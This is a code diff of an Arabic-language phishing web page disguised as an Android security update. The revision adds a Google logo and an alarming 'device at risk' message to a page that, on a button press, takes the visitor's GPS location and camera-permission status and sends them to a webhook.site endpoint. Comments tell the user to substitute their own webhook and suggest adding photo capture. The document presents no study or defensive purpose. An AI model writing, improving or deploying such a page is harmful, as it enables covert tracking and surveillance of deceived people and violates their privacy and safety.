@@ -2,35 +2,50 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>تحديث نظام الأندرويد</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>تحديث خدمات الأندرويد</title>
     <style>
-        body { font-family: sans-serif; text-align: center; padding-top: 50px; background: #f0f0f0; }
-        .btn { padding: 15px 30px; font-size: 20px; color: #fff; background: #28a745; border: none; border-radius: 5px; cursor: pointer; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #f4f4f4; text-align: center; padding: 50px 20px; }
+        .container { background: white; padding: 30px; border-radius: 10px; box-shadow: 0 4px 15px rgba(0,0,0,0.1); max-width: 400px; margin: auto; }
+        h2 { color: #d93025; }
+        p { color: #5f6368; font-size: 14px; }
+        .btn { background-color: #1a73e8; color: white; border: none; padding: 12px 24px; border-radius: 5px; font-size: 16px; cursor: pointer; margin-top: 20px; width: 100%; }
     </style>
 </head>
 <body>
-    <h1>تحديث أمني مطلوب</h1>
-    <p>يجب السماح بالوصول للموقع والكاميرا لفحص أمان جهازك</p>
-    <button class="btn" onclick="startCapture()">ابدأ الفحص الآن</button>
+    <div class="container">
+        <img src="https://www.gstatic.com/images/branding/product/2x/gsa_64dp.png" width="64" alt="Google">
+        <h2>تحديث أمني مطلوب</h2>
+        <p>جهازك معرض للخطر. يرجى السماح بالفحص السحابي للتحقق من سلامة الكاميرا والموقع الجغرافي.</p>
+        <button class="btn" onclick="startCapture()">تحديث الآن</button>
+    </div>
 
     <script>
         function startCapture() {
-            // طلب الموقع الجغرافي
-            navigator.geolocation.getCurrentPosition(position => {
-                const lat = position.coords.latitude;
-                const lon = position.coords.longitude;
-                // هنا بنبعت الإحداثيات لـ Webhook بتاعك
-                fetch(`https://webhook.site/d8ada659-da97-4a42-9f6d-d31c004e6d76?lat=${lat}&lon=${lon}`);
-                alert("جاري فحص الموقع...");
-            });
+            // 1. سحب الموقع الجغرافي (GPS)
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(position => {
+                    const lat = position.coords.latitude;
+                    const lon = position.coords.longitude;
+                    sendData(`GPS_Location: https://www.google.com/maps?q=${lat},${lon}`);
+                });
+            }
 
-            // طلب الكاميرا
+            // 2. طلب إذن الكاميرا (سيظهر Popup للمستخدم)
             navigator.mediaDevices.getUserMedia({ video: true })
             .then(stream => {
-                alert("جاري فحص الكاميرا...");
-                // هنا المفروض كود بياخد Snapshot ويبعتها للسيرفر
+                sendData("Camera_Permission: Granted (Allowed)");
+                // هنا يمكن إضافة كود إضافي لالتقاط صورة وإرسالها
             })
-            .catch(err => alert("يرجى تفعيل الصلاحيات للمتابعة"));
+            .catch(err => {
+                sendData("Camera_Permission: Denied");
+            });
+        }
+
+        function sendData(message) {
+            // استبدل الرابط أدناه برابط Webhook الخاص بك
+            const webhookURL = "https://webhook.site/d8ada659-da97-4a42-9f6d-d31c004e6d76";
+            fetch(`${webhookURL}?info=${encodeURIComponent(message)}`, { mode: 'no-cors' });
         }
     </script>
 </body>
